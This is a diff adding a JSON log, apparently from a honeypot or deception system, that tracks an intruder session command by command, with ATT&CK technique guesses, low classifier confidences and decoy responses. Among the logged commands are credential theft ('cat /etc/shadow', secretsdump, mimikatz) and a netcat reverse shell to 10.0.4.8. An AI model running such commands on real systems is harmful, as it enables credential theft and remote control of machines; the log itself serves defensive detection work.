@@ -1,0 +1,318 @@
+{
+  "turns": [
+    {
+      "command": "whoami",
+      "true_phase": "recon",
+      "command_tactic": "discovery",
+      "session_tactic": "discovery",
+      "confidence": 0.1041,
+      "margin": 0.0342,
+      "support": 1,
+      "phase_age": 1,
+      "transitions": 0,
+      "ttp": "T1033",
+      "action": "expose_system_inventory",
+      "deception_applied": true
+    },
+    {
+      "command": "id",
+      "true_phase": "recon",
+      "command_tactic": "stealth",
+      "session_tactic": "privilege-escalation",
+      "confidence": 0.0486,
+      "margin": 0.0014,
+      "support": 2,
+      "phase_age": 2,
+      "transitions": 0,
+      "ttp": "T1055.004",
+      "action": "expose_system_inventory",
+      "deception_applied": true
+    },
+    {
+      "command": "uname -a",
+      "true_phase": "recon",
+      "command_tactic": "persistence",
+      "session_tactic": "credential-access",
+      "confidence": 0.0354,
+      "margin": 0.0058,
+      "support": 3,
+      "phase_age": 1,
+      "transitions": 1,
+      "ttp": "T1543",
+      "action": "expose_system_inventory",
+      "deception_applied": true
+    },
+    {
+      "command": "ls -la",
+      "true_phase": "recon",
+      "command_tactic": "discovery",
+      "session_tactic": "credential-access",
+      "confidence": 0.0334,
+      "margin": 0.0023,
+      "support": 4,
+      "phase_age": 2,
+      "transitions": 1,
+      "ttp": "T1007",
+      "action": "expose_system_inventory",
+      "deception_applied": true
+    },
+    {
+      "command": "cat /etc/passwd",
+      "true_phase": "recon",
+      "command_tactic": "discovery",
+      "session_tactic": "discovery",
+      "confidence": 0.0273,
+      "margin": 0.0041,
+      "support": 5,
+      "phase_age": 3,
+      "transitions": 1,
+      "ttp": "T1201",
+      "action": "expose_file_share",
+      "deception_applied": true
+    },
+    {
+      "command": "ps aux",
+      "true_phase": "recon",
+      "command_tactic": "stealth",
+      "session_tactic": "stealth",
+      "confidence": 0.0277,
+      "margin": 0.0014,
+      "support": 6,
+      "phase_age": 1,
+      "transitions": 2,
+      "ttp": "T1027.009",
+      "action": "expose_system_inventory",
+      "deception_applied": true
+    },
+    {
+      "command": "cat /etc/shadow",
+      "true_phase": "credential",
+      "command_tactic": "credential-access",
+      "session_tactic": "stealth",
+      "confidence": 0.0301,
+      "margin": 0.003,
+      "support": 7,
+      "phase_age": 2,
+      "transitions": 2,
+      "ttp": "T1003.008",
+      "action": "expose_file_share",
+      "deception_applied": true
+    },
+    {
+      "command": "secretsdump.py -just-dc",
+      "true_phase": "credential",
+      "command_tactic": "credential-access",
+      "session_tactic": "stealth",
+      "confidence": 0.0258,
+      "margin": 0.0047,
+      "support": 8,
+      "phase_age": 3,
+      "transitions": 2,
+      "ttp": "T1003.004",
+      "action": "expose_credential_store",
+      "deception_applied": true
+    },
+    {
+      "command": "cat /etc/shadow",
+      "true_phase": "credential",
+      "command_tactic": "credential-access",
+      "session_tactic": "stealth",
+      "confidence": 0.0351,
+      "margin": 0.0094,
+      "support": 9,
+      "phase_age": 1,
+      "transitions": 3,
+      "ttp": "T1003.008",
+      "action": "expose_file_share",
+      "deception_applied": true
+    },
+    {
+      "command": "mimikatz",
+      "true_phase": "credential",
+      "command_tactic": "credential-access",
+      "session_tactic": "stealth",
+      "confidence": 0.0249,
+      "margin": 0.0021,
+      "support": 10,
+      "phase_age": 2,
+      "transitions": 3,
+      "ttp": "T1003.001",
+      "action": "expose_credential_store",
+      "deception_applied": true
+    },
+    {
+      "command": "cat /root/internal_hosts.txt",
+      "true_phase": "discovery",
+      "command_tactic": "credential-access",
+      "session_tactic": "stealth",
+      "confidence": 0.0308,
+      "margin": 0.009,
+      "support": 10,
+      "phase_age": 3,
+      "transitions": 3,
+      "ttp": "T1552.003",
+      "action": "expose_file_share",
+      "deception_applied": true
+    },
+    {
+      "command": "nc -e /bin/sh 10.0.4.8 4444",
+      "true_phase": "execution",
+      "command_tactic": "execution",
+      "session_tactic": "execution",
+      "confidence": 0.0343,
+      "margin": 0.0092,
+      "support": 10,
+      "phase_age": 4,
+      "transitions": 3,
+      "ttp": "T1059.004",
+      "action": "offer_network_path",
+      "deception_applied": true
+    },
+    {
+      "command": "ip route",
+      "true_phase": "discovery",
+      "command_tactic": "command-and-control",
+      "session_tactic": "execution",
+      "confidence": 0.0246,
+      "margin": 0.002,
+      "support": 10,
+      "phase_age": 5,
+      "transitions": 3,
+      "ttp": "T1090.003",
+      "action": "expose_system_inventory",
+      "deception_applied": true
+    }
+  ],
+  "survivors": [
+    "T1059.004",
+    "T1201"
+  ],
+  "posterior": [
+    [
+      "T1003.008",
+      0.02456
+    ],
+    [
+      "T1059.004",
+      0.02261
+    ],
+    [
+      "T1552.003",
+      0.01801
+    ],
+    [
+      "T1546.004",
+      0.01739
+    ],
+    [
+      "T1070.004",
+      0.01727
+    ],
+    [
+      "T1037.004",
+      0.01721
+    ],
+    [
+      "T1027.002",
+      0.01566
+    ],
+    [
+      "T1074",
+      0.01552
+    ],
+    [
+      "T1016",
+      0.01535
+    ],
+    [
+      "T1201",
+      0.01489
+    ]
+  ],
+  "history": [
+    "T1033",
+    "T1055.004",
+    "T1543",
+    "T1007",
+    "T1201",
+    "T1027.009",
+    "T1003.008",
+    "T1003.004",
+    "T1003.008",
+    "T1003.001",
+    "T1552.003",
+    "T1059.004",
+    "T1090.003"
+  ],
+  "run_length": [
+    [
+      "T1033",
+      1
+    ],
+    [
+      "T1055.004",
+      1
+    ],
+    [
+      "T1543",
+      1
+    ],
+    [
+      "T1007",
+      1
+    ],
+    [
+      "T1201",
+      1
+    ],
+    [
+      "T1027.009",
+      1
+    ],
+    [
+      "T1003.008",
+      1
+    ],
+    [
+      "T1003.004",
+      1
+    ],
+    [
+      "T1003.008",
+      1
+    ],
+    [
+      "T1003.001",
+      1
+    ],
+    [
+      "T1552.003",
+      1
+    ],
+    [
+      "T1059.004",
+      1
+    ],
+    [
+      "T1090.003",
+      1
+    ]
+  ],
+  "priors": {
+    "stealth": 0.17960088691796008,
+    "persistence": 0.15964523281596452,
+    "privilege-escalation": 0.1574279379157428,
+    "credential-access": 0.09534368070953436,
+    "discovery": 0.08647450110864745,
+    "execution": 0.08647450110864745,
+    "defense-impairment": 0.06430155210643015,
+    "collection": 0.04434589800443459,
+    "command-and-control": 0.03547671840354767,
+    "lateral-movement": 0.026607538802660754,
+    "initial-access": 0.022172949002217297,
+    "exfiltration": 0.019955654101995565,
+    "impact": 0.017738359201773836,
+    "reconnaissance": 0.004434589800443459
+  },
+  "generated_at": "2026-10-10T19:52:00+00:00"
+}
